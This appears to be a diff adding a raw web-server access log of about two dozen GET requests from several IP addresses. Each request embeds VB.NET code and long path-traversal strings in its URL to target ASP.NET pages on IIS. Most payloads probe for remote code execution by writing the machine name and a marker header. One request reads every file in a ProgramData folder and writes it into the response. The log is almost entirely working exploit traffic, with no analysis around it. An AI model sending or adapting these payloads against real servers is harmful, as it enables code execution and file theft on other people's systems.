@@ -1,0 +1,447 @@
+198.51.100.23 12/Dec/2026:01:17:26 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“bc8ae619”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+198.51.100.23 12/Dec/2026:01:17:34 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“bc8ae619”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+198.51.100.23 12/Dec/2026:01:17:43 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“bc8ae619”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+203.0.113.77 12/Dec/2026:03:40:55 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“aba166a7”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+203.0.113.77 12/Dec/2026:03:41:02 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“aba166a7”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+203.0.113.77 12/Dec/2026:03:41:09 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“aba166a7”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+203.0.113.77 12/Dec/2026:03:41:55 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+Dim x27d4
+For Each f In IO.Directory.GetFiles(Replace(“C:.ProgramData.TwIISt”,“.”,ChrW(92)),ChrW(42),1):r.WriteFile(f):Next
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:06:55:16 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“a7e222ac”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:06:55:17 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“a7e222ac”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:06:55:18 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“a7e222ac”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:06:55:18 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“a7e222ac”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:06:55:20 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“a7e222ac”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.16384_en-us_2aef58cb4c83e7e4/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:06:55:21 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“a7e222ac”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.17031_en-us_2b224b0f4c5e3256/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:14:02:31 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“f52bbde1”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:14:02:32 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“f52bbde1”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:14:02:33 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“f52bbde1”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:14:02:34 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“f52bbde1”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:14:02:34 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“f52bbde1”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.16384_en-us_2aef58cb4c83e7e4/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:14:02:36 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“f52bbde1”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.17031_en-us_2b224b0f4c5e3256/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:22:40:34 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“24e5e568”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:22:40:36 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“24e5e568”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:22:40:36 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“24e5e568”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:22:40:38 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“24e5e568”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:22:40:39 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“24e5e568”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.16384_en-us_2aef58cb4c83e7e4/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
+192.0.2.146 12/Dec/2026:22:40:40 +0000
+GET /(X(A))/:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Write(“NEMESIIS-R”)
+r.Write(“CE:”)
+r.Write(System.Environment.MachineName)
+r.Headers(“X-NemesIIS”)=“24e5e568”
+r.Flush
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'/.../.../.../.../.../.../.../.../Windows/WinSxS/msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.17031_en-us_2b224b0f4c5e3256/logon.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..\x5C..?x HTTP/1.1
+===
